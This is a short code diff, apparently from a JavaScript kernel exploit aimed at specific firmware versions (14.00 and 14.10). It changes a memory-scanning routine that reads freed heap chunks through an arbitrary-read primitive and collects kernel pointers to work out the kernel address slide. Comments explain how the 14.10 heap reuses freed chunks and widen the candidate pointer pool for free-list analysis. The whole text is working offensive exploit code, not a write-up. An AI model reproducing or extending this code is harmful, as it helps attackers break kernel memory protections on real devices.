@@ -306,7 +306,7 @@ function p756DupRaw(t, fd, count) {
   return arr;
 }
 function p756Scan(addr, pages) {
-  const res = {pat:0, zero:0, kptr:0, other:0, pages:'', cap4k:[], cap8k:[], cap16k:[], tails:[], ptrs:[]};
+  const res = {pat:0, zero:0, kptr:0, other:0, pages:'', cap4k:[], cap8k:[], cap16k:[], tails:[], ptrs:[], pobjs:[]};
   let b;
   try { b = read_buffer(addr, pages * P756_SZ); } catch (e) { res.err = String(e); return res; }
   let ps = [];
@@ -329,8 +329,14 @@ function p756Scan(addr, pages) {
       // 0xffffffff90dbd910 / 0xffffffffa02f3db7 (P756S, kernel .text band
       // 0xffffffff80000000+slide), ABOVE the old 0xffffffff00000000 cutoff that
       // encoded the 14.00 base. Widened to cover both firmware generations.
+      // 2026-12-19 LNKtwo/.59-bench: the 14.10 kernel heap reuses the freed dup
+      // chunks DIFFERENTLY than 14.00 — the scanned pages are kernel-pointer-dense
+      // (the K-pattern in c1pages) instead of near-empty, so the tail8/pz>=2040
+      // criteria never fire. The ptrs list is the 14.10 candidate pool: the cap is
+      // raised 20->64 and the entries carry structured offsets for the offline
+      // free-list pattern analysis.
       if (x !== 0n && (x & 0x3fffn) === 0n && x >= 0xffff800000000000n && x < 0x10000000000000000n) {
-        if (res.ptrs.length < 20) res.ptrs.push(`p${pg}+0x${oo.toString(16)}=0x${x.toString(16)}`);
+        if (res.ptrs.length < 64) { res.ptrs.push(`p${pg}+0x${oo.toString(16)}=0x${x.toString(16)}`); res.pobjs.push({pg: pg, off: oo, big: x, pz: pz}); }
         if (oo === 8) tail8 = x;
       }
     }
